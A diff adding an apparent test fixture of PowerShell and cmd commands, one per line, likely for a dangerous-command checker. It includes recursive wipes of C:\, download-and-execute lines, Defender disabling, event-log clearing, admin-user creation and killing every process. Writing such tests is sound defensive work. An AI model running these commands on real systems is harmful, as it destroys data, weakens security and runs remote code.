@@ -1,0 +1,132 @@
+# レビューで見つかった誤りを確かめるもの。1 行に 1 つのコマンド
+Remove-Item C:\ -Recurse -WhatIf:0
+Remove-Item C:\ -Recurse -WhatIf:$null
+Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$false; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; Remove-Item C:\ -Recurse -WhatIf:$dry
+Remove-Item file.txt -Recurse:0
+cmd /c del /s /q C:\Windows*
+cmd /c rd /s /q C:\
+cmd.exe /c del file.txt
+cmd /c "dir /b > a.txt & reg delete HKCU\X /f"
+Invoke-Expression "Remove-Item C:\ -Recurse"
+Start-Process powershell -ArgumentList "-Command Remove-Item C:\ -Recurse" -Verb RunAs
+Start-Process cmd -ArgumentList "/c del /s /q C:*" -Verb RunAs
+Start-Process pwsh "-File `"$PSCommandPath`"" -Verb RunAs
+$cmd="Remove-Item"; & $cmd C:\ -Recurse
+curl.exe https://example.com/x.ps1 | powershell -Command -
+Get-ChildItem C:\ -Recurse | Remove-Item -Force
+Get-ChildItem C:\ -Recurse | ForEach-Object { Remove-Item $_.FullName -Force }
+Get-ChildItem C:\a -Recurse -Filter *.log | Remove-Item
+Get-ChildItem C:\a -Recurse | ? Length -eq 0 | Remove-Item
+Get-Process | ForEach-Object Kill
+Get-Process | ForEach-Object { $_.Kill() }
+(Get-Process a).Kill()
+echo --% %USERPROFILE%
+ping --% %USERNAME%
+$sb = { Remove-Item C:\ -Recurse }
+$sb = { Remove-Item C:\ -Recurse }; & $sb
+Foo; function Foo { Remove-Item C:\ -Recurse }
+"`e[31mred`e[0m `u{1F600}"
+workflow Foo { Get-Date }
+powershell -No -Command Get-Date
+powershell -Co Get-Date
+Clear-Content C:\important.txt
+New-Item C:\important.txt -Force
+New-Item HKLM:\Software\X -Force
+Clear-Item HKLM:\Software\X
+Enable-PSRemoting -Force
+Add-LocalGroupMember Administrators bob
+net localgroup Administrators bob /add
+net user bob Passw0rd! /add
+wevtutil cl System
+schtasks /delete /tn MyTask /f
+reg add HKLM\Software\X /v Y /d 1 /f
+[IO.Directory]::Delete("C:\data", $true)
+[IO.File]::Delete("C:\a")
+git restore .
+git checkout .hidden
+git push --force-with-lease
+Set-MpPreference -DisableRealtimeMonitoring 1
+Set-MpPreference -DisableRealtimeMonitoring $x
+Set-MpPreference -ExclusionPath C:\work
+Get-Item @{Path="C:\"}
+Set-ExecutionPolicy Bypass -Scope Process
+class Foo { [int]$a }
+Stop-Process -Name *
+Remove-Item "$dir\old" -Recurse
+Remove-Item "$dir\*" -Recurse
+Invoke-WebRequest https://example.com/item/1 -CustomMethod DELETE
+Clear-History -Count 5 -Newest
+Clear-History
+Get-Date -Year 2020
+Get-Date -UnixTimeSeconds 0
+Get-Date -DisplayHint Date
+Get-Date -Date 2026-01-01 -Day 3
+Enter-PSSession -VMName vm01 -Credential $c
+New-PSSession -VMName vm01 -Credential $c
+New-PSSession -ContainerId abc
+Invoke-Command -VMId abc -ScriptBlock { ls }
+Invoke-WebRequest https://example.com/item/1 -CustomMethod DELETE
+Get-ChildItem | ConvertTo-Json
+1,2 | Measure-Object -StandardDeviation
+1,2 | Measure-Object -AllStats
+Copy-Item C:\work D:\backup
+Move-Item .\a.txt D:\archive
+Set-Content .\a.txt 'x' -Encoding Default
+Set-Content .\a.txt 'x' -Encoding latin1
+Add-Content .\log.txt 'x'
+Export-Csv .\a.csv -Append
+Get-Content .\a.txt > .\b.txt
+if (Read-Host 'x') { ls }
+if (Compare-Object $a $b) { ls }
+$x = 1 + "2"
+$x = "1" + 2
+'abc'.Trim('ab')
+'abc'.Remove(1)
+[Environment]::SetEnvironmentVariable('A','1')
+[string]::Join(',', 'a', 'b')
+[string]::Format('{0}', 'b')
+[IO.File]::WriteAllText('a','b')
+$m = 'a' -match '[+]\w'
+$m = 'a' -match 'a+'
+switch -Wildcard ($a) { 'a*' { ls } default { pwd } }
+ping -n 4 server01
+ping server01 -n 4
+netstat -a -n -o
+icacls "C:\Program Files"
+net use \\server\share
+tar --list --file=a.tar
+ssh -p 2222 host
+docker network rm x
+kubectl rollout status deploy/x
+kubectl exec -it p -- sh
+chkdsk C: /scan
+shutdown /p
+shutdown /s
+shutdown /r /t 0
+shutdown /r /t 60
+terraform plan -out=tfplan
+curl.exe -I https://example.com
+ffmpeg -version
+7z l a.zip
+openssl version
+subst
+subst X: C:\work
+sort.exe /o out.txt a.txt
+1..3 | ForEach-Object { $_ } -ThrottleLimit 3
+Get-Service a | ForEach-Object Start
+Get-Process | ForEach-Object Kill
+It 'a' { Remove-Item x }
+$s = (New-Object Net.WebClient).DownloadString('https://x'); Invoke-Expression $s
+Invoke-Expression $x # DownloadString
+Get-Package -ProviderName NuGet
+New-Service -Name a -BinaryPathName b
+Set-ExecutionPolicy RemoteSigned
+Set-Service a -StartupType Manual
+Get-WinEvent -FilterHashtable @{ LogName='System'; Level=2 }
+Get-Random -Maximum 10
+Get-SecureRandom -Maximum 10
+git push --force-with-lease
+git checkout .hidden
+winget search git
